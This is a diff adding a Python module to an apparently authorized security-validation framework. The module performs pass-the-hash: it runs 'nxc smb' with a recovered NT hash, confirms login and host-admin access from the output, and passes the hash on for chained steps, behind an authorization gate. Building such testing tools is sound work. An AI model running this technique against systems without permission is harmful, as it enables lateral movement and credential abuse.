@@ -1,0 +1,137 @@
+"""Authenticate to SMB with a recovered NT hash and prove host admin access."""
+from __future__ import annotations
+
+import re
+import tempfile
+from pathlib import Path
+
+from .. import proof, states
+from ..recommend import ParamSpec, values
+from .base import (CAP_NT_HASH, Capability, ExecutorContext, StepRecord,
+                   ValidationExecutor, redact_argv)
+
+
+_HASH = re.compile(r"(?i)^(?:[0-9a-f]{32}:|:)?[0-9a-f]{32}$")
+_SUCCESS = re.compile(
+    r"(?im)^\s*SMB\s+\S+\s+445\s+\S+\s+\[\+\]\s+"
+    r"(?P<realm>[\w.-]+)\\(?P<account>[\w.$-]+):")
+
+
+class PassTheHashExecutor(ValidationExecutor):
+    technique = "PASS-THE-HASH"
+    technique_class = "lateral_movement"
+    terminal_kind = "authn_success"
+    mutating = False
+    verified_recipe = True  # GOAD braavos: SAM RID-500 hash reauthenticated over SMB
+    pre = frozenset({states.S_NT_HASH_CREDS})
+    eff = frozenset({states.local_admin_for("<target>")})
+    recipe_ref = ("nxc smb <target_host> -d <realm>/--local-auth -u <account> "
+                  "-H <recovered NT hash>; require an independent [+] login and "
+                  "Pwn3d marker for host-admin capability")
+
+    def param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
+        return [ParamSpec(name="target_host", kind="target_host",
+                          description="Host to authenticate to using the recovered NT hash.",
+                          recommended=finding.host or "",
+                          rationale="Use the selected SMB target.")]
+
+    def target_identity(self, ctx, finding, params) -> dict:
+        host = values(params)["target_host"]
+        identity = dict(ctx.config.resolve_target_identity(host))
+        auth = self._auth(ctx, host)
+        if auth is not None:
+            identity["principal"] = f"{auth[1]}\\{auth[2]}"
+        return identity
+
+    def chain_eff(self, ctx, finding) -> frozenset:
+        host = self._params(ctx, finding)["target_host"].value
+        return frozenset({states.local_admin_for(host)}) if host else frozenset()
+
+    def steps_preview(self, ctx, finding, params) -> list[str]:
+        return ["nxc smb <target_host> <recovered NT hash> (independent SMB login)"]
+
+    def _auth(self, ctx: ExecutorContext, host: str) -> tuple[list[str], str, str] | None:
+        caps = ctx.input_caps or {}
+        nt_hash = caps.get("nt_hash") or ctx.config.nt_hash
+        principal = caps.get("principal") or ctx.config.username or ""
+        if not isinstance(nt_hash, str) or not _HASH.fullmatch(nt_hash):
+            return None
+        if not isinstance(principal, str) or not principal:
+            return None
+        if "\\" in principal:
+            realm, account = principal.rsplit("\\", 1)
+        elif "@" in principal:
+            account, realm = principal.rsplit("@", 1)
+        else:
+            realm, account = ctx.config.domain, principal
+        if not re.fullmatch(r"[\w.-]+", realm) or not re.fullmatch(r"[\w.$-]+", account):
+            return None
+        identity = ctx.config.resolve_target_identity(host)
+        netbios = (identity.get("netbios") or identity.get("host_id") or "").casefold()
+        local = realm.casefold() == netbios
+        auth = ["--local-auth"] if local else ["-d", realm]
+        return (["nxc", "smb", host, *auth, "-u", account, "-H", nt_hash],
+                realm, account)
+
+    def execute(self, ctx: ExecutorContext, finding, params) -> dict:
+        host = values(params)["target_host"]
+        gate = {"classifier": "not_required", "op": None}
+        artifact = {
+            "steps": [], "gate": gate,
+            "mutation": {"applied": False,
+                         "rollback": {"performed": False, "method": None,
+                                      "verified": True}},
+            "terminal_fact": None, "complete": False, "errors": [],
+        }
+        verdict = ctx.authorizer.authorize("pass_the_hash", {"target_host": host})
+        if verdict == "denied":
+            gate.update(classifier="denied", op="pass_the_hash")
+            artifact["errors"].append("gate_denied:pass_the_hash")
+            return artifact
+        if verdict == "approved":
+            gate.update(classifier="approved", op="pass_the_hash")
+        auth = self._auth(ctx, host)
+        if auth is None:
+            artifact["errors"].append("missing_nt_hash_auth")
+            return artifact
+        argv, realm, account = auth
+        output_dir = Path(ctx.output_dir)
+        output_dir.mkdir(parents=True, exist_ok=True)
+        with tempfile.TemporaryDirectory(prefix=".nxc-pth-", dir=output_dir) as nxc_path:
+            result = ctx.runner.run(argv, env={**(ctx.env or {}), "NXC_PATH": nxc_path},
+                                    timeout=ctx.config.tool_timeout_s)
+        output = (result.stdout or "") + "\n" + (result.stderr or "")
+        authenticated = (result.returncode == 0 and not result.error and not result.timed_out
+                         and any(m["realm"].casefold() == realm.casefold()
+                                 and m["account"].casefold() == account.casefold()
+                                 for m in _SUCCESS.finditer(output)))
+        admin = authenticated and "(Pwn3d!)" in output
+        artifact["steps"].append(StepRecord(
+            name="nt_hash_smb_login", ok=authenticated,
+            argv_display=redact_argv(argv), returncode=result.returncode,
+            note="SMB hash authentication confirmed" if authenticated
+                 else "SMB hash authentication not confirmed").as_step())
+        artifact["complete"] = authenticated
+        artifact["_admin"] = admin
+        artifact["_hash"] = argv[-1] if admin else None
+        artifact["_principal"] = f"{realm}\\{account}" if admin else None
+        artifact["_host"] = host
+        artifact["terminal_fact"] = proof.build_terminal_fact(
+            self.terminal_kind, ok=authenticated,
+            impersonated=f"{realm}\\{account}",
+            predicate=f"authenticated to SMB on {host} using an NT hash",
+            proof_token=proof.proof_token(self.technique, realm, account, host,
+                                          "authn_success" if authenticated else "authn_failed"),
+            extra={"local_admin": admin})
+        if not authenticated:
+            artifact["errors"].append("nt_hash_login_not_confirmed")
+        return artifact
+
+    def produced(self, ctx, finding, params, artifact) -> list[Capability]:
+        if not artifact.get("_admin"):
+            return []
+        return [Capability(state=states.local_admin_for(artifact["_host"]),
+                           channel=CAP_NT_HASH, value=artifact["_hash"],
+                           principal=artifact["_principal"],
+                           domain=artifact["_principal"].rsplit("\\", 1)[0],
+                           source_technique=self.technique)]
